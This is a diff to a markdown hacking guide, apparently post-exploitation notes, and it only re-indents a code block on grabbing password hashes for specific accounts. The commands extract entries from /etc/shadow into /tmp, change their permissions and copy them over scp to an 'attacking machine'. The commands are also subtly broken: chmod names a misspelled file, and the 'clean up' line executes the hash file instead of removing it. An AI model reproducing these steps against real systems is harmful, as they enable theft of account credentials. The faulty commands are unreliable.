@@ -15,10 +15,10 @@ Another way that the hashes can be grabbed is through copying shadow to /tmp/sha
 ### How to only grab specific hashes
 If you want to grab password hashes from shadow for specific accounts that can be done using the following commands. The process will be very similar to the one shown above with slight changes to specify which hashes to grab. The commands used to do this are as follows:
 ``` 
-    grep -E '^(user|user|user)' /etc/shadow > /tmp/shadow
-    chmod 644 /tmp/shaodw
-    # from attacking machine
-    scp user@target_ip:/tmp/shadow ./filename
-    # clean up
-    ssh user@target_ip "sudo /tmp/shadow"
+grep -E '^(user|user|user)' /etc/shadow > /tmp/shadow
+chmod 644 /tmp/shaodw
+ # from attacking machine
+scp user@target_ip:/tmp/shadow ./filename
+ # clean up
+ssh user@target_ip "sudo /tmp/shadow"
 ```
